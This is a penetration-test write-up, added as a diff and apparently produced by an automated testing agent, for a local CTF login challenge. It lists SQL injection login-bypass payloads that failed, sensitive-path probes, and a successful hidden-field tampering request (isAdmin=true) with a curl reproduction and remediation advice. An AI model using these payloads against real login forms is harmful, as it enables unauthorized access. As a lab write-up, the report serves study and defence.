@@ -1,0 +1,173 @@
+# 渗透测试报告: AUTH 01 登录绕过
+
+## 1. 概述
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32827/ |
+| 测试时间 | 2026-12-03 17:26 ~ 17:42 |
+| 测试类型 | CTF Web 安全挑战 - 认证绕过 |
+| 最终结果 | 成功绕过登录表单，获取 flag |
+
+## 2. Flag
+
+```
+flag{1d0287b6-9de1-4c01-9d39-40aeed9d310d}
+```
+
+- **发现位置**: http://127.0.0.1:32827/index.php 响应体（POST 认证成功页面）
+- **触发请求**: `POST /index.php` with body `username=admin&password=admin&isAdmin=true`
+- **风险类型**: 认证绕过（参数篡改）
+- **严重度**: Critical
+
+## 3. 目标信息
+
+### 3.1 技术栈
+
+| 组件 | 版本 |
+|------|------|
+| Web Server | Apache/2.4.25 (Debian) |
+| 语言 | PHP/5.6.40 |
+| 页面标题 | AUTH 01 |
+
+### 3.2 表单结构
+
+通过 GET 请求获取 `/index.php` 源码，解析得到：
+
+- **Form Action**: `index.php`
+- **Form Method**: `POST`
+- **Input Fields**:
+  - `username` (type=text)
+  - `password` (type=password)
+  - `isAdmin` (type=hidden, value=`false`)
+
+关键发现：表单包含隐藏字段 `isAdmin`，默认值为字符串 `"false"`，后端极可能直接读取该参数判断用户角色。
+
+### 3.3 路径枚举结果
+
+对以下 15 个敏感路径进行 GET 探测，全部返回 HTTP 404：
+
+`/flag.php`, `/admin.php`, `/admin/`, `/robots.txt`, `/.git/config`, `/.env`, `/index.php.bak`, `/index.php~`, `/index.php.swp`, `/www.zip`, `/backup/`, `/login.php`, `/api/`, `/dashboard.php`, `/welcome.php`
+
+结论：目标仅暴露 `/index.php` 单一入口，无源码泄露或额外可达端点。
+
+## 4. 攻击路径与结果
+
+### 4.1 SQL 注入（证伪）
+
+**测试范围**: 累计 13 组 payload，覆盖万能密码、注释变体、布尔差异三类。
+
+| 测试组 | Payload 示例 | 响应状态 | 响应体大小 | 结果 |
+|--------|-------------|----------|-----------|------|
+| 万能密码 | `' OR 1=1 --+` | 200 | 3223 | 无差异 |
+| 万能密码 | `' OR 1=1#` | 200 | 3223 | 无差异 |
+| 万能密码 | `' OR '1'='1` | 200 | 3223 | 无差异 |
+| 万能密码 | `admin'--` | 200 | 3223 | 无差异 |
+| 注释变体 | `' OR 1=1;#` | 200 | 3223 | 无差异 |
+| 注释变体 | `' OR 1=1/*` | 200 | 3223 | 无差异 |
+| 编码变体 | 双重 URL 编码 | 200 | 3223 | 无差异 |
+| 括号闭合 | `admin') OR (1)=(1` | 200 | 3223 | 无差异 |
+| 布尔 TRUE | `admin' AND 1=1 --+` | 200 | 3223 | 无差异 |
+| 布尔 FALSE | `admin' AND 1=2 --+` | 200 | 3223 | 无差异 |
+
+**对照组**: `username=invalid_user&password=wrong_pass&isAdmin=false` -> 200, 3223 bytes, "Incorrect username/password!"
+
+**结论**: SQL 注入路径彻底证伪。后端未将用户输入拼入 SQL 查询，使用了参数化查询或严格输入过滤。布尔 AND 1=1 与 AND 1=2 返回完全相同的响应体，进一步确认 SQL 语句未被执行。
+
+### 4.2 认证逻辑缺陷与参数篡改（成功）
+
+**测试方法**: 基于子任务 1-1 发现的隐藏字段 `isAdmin=false`，系统性测试参数篡改变体。
+
+| 序号 | Payload | 响应体大小 | 响应内容 | 判定 |
+|------|---------|-----------|----------|------|
+| 1 | `username=admin&password=admin&isAdmin=true` | **3311** | Welcome Admin + flag | **绕过成功** |
+| 2 | `username=admin&password=admin&isAdmin=1` | 3223 | Incorrect username/password! | 失败 |
+| 3 | `username=admin&password=admin&isAdmin=True` | 3223 | Incorrect username/password! | 失败 |
+| 4 | `username=admin&password=admin&isAdmin=false` | 3223 | Incorrect username/password! | 基线对照 |
+| 5 | `username[]=admin&password[]=admin&isAdmin[]=true` | 3223 | Incorrect username/password! | 失败 |
+| 6 | `username=&password=&isAdmin=false` | 3223 | Incorrect username/password! | 失败 |
+| 7 | `username=admin&username=hacker&password=x&isAdmin=false` | 3223 | Incorrect username/password! | 失败 |
+
+**关键观察**:
+
+- 仅 `isAdmin=true`（小写字符串）触发非基线响应（3311 bytes vs 基线 3223 bytes）
+- `isAdmin=1` 和 `isAdmin=True` 均不生效，说明后端使用严格字符串比较（如 `$_POST['isAdmin'] === 'true'`），而非 PHP `==` 松散比较
+- 数组参数 `isAdmin[]=true` 不生效，后端未处理数组类型输入
+- 空值、重复参数等变体均无差异
+
+### 4.3 其他攻击面（未触发差异）
+
+| 测试类型 | 结果 |
+|----------|------|
+| HTTP 方法变换 (GET/PUT) | 返回基线错误响应 |
+| Content-Type 变换 (application/json) | 返回基线错误响应 |
+| 敏感路径枚举 (15路径) | 全部 404 |
+| 源码备份文件探测 | 全部 404 |
+
+## 5. 漏洞根因分析
+
+**漏洞成因**: 后端认证逻辑直接信任客户端 POST 参数 `isAdmin` 作为权限标志位，未在服务端独立校验用户角色。
+
+**推测的后端代码逻辑**:
+
+```php
+<?php
+if ($_POST['isAdmin'] === 'true') {
+    // 直接返回管理员视图（含 flag）
+    echo "Welcome Admin";
+    echo "Congratulations, here is the flag: flag{...}";
+} else {
+    // 执行正常认证校验
+    if ($username === 'correct_user' && $password === 'correct_pass') {
+        // 普通用户登录成功
+    } else {
+        echo "Incorrect username/password!";
+    }
+}
+?>
+```
+
+**核心缺陷**: 权限判断依赖客户端可控参数，且该判断位于正常认证流程之前或之外，攻击者无需知道正确的用户名密码即可通过设置 `isAdmin=true` 进入管理员分支。
+
+## 6. 复现步骤
+
+```bash
+curl -X POST http://127.0.0.1:32827/index.php \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  -d "username=admin&password=admin&isAdmin=true"
+```
+
+预期响应: HTTP 200, 包含 `<h2>Welcome Admin</h2>` 和 flag 字符串。
+
+## 7. 修复建议
+
+1. **服务端权限校验**: 用户角色必须由服务端 Session/Token 独立管理，禁止从客户端请求参数中读取权限标志
+2. **移除隐藏字段依赖**: 前端表单不应包含可被篡改的权限控制字段（如 `isAdmin`）
+3. **认证与授权分离**: 身份认证（验证用户是谁）和授权（验证用户能做什么）应在服务端分层执行
+4. **升级 PHP 版本**: PHP 5.6 已停止维护，存在已知安全风险，建议升级至 PHP 8.x
+
+## 8. 风险记录
+
+已通过 cybersecurity-risk 工具落库：
+
+| 字段 | 值 |
+|------|-----|
+| 标题 | 登录表单隐藏字段 isAdmin 参数篡改导致认证绕过 |
+| 类型 | auth-bypass |
+| 严重度 | high |
+| 目标 | http://127.0.0.1:32827/index.php |
+| 触发参数 | isAdmin |
+| Payload | `username=admin&password=admin&isAdmin=true` |
+| 请求文件 | /home/djx/yakit-projects/temp/http-request-1376456422.txt |
+| 响应文件 | /home/djx/yakit-projects/temp/http-response-3375885633.txt |
+
+## 9. 执行统计
+
+| 指标 | 数值 |
+|------|------|
+| 总 HTTP 请求数 | 33 |
+| SQL 注入 payload 数 | 13 |
+| 认证逻辑测试数 | 12 |
+| 路径枚举数 | 15 |
+| 子任务完成数 | 6/6 |
+| 执行耗时 | 约 16 分钟 |
